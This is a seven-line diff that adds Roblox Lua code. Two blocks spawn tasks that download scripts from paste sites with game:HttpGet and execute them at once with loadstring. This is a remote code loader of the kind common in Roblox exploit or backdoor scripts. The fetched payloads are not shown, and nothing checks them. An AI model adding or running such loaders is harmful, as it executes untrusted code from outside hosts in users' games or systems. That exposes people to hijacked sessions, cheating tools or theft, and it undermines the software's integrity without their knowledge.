@@ -1,0 +1,7 @@
+task.spawn(function()
+    loadstring(game:HttpGet("https://pastefy.app/z6q71sHY/raw"))()
+end)
+
+task.spawn(function()
+    loadstring(game:HttpGet("https://paste.fe4r.click/raw/fa79867d-ae90-4720-aafa-48c337c908e9"))()
+end)
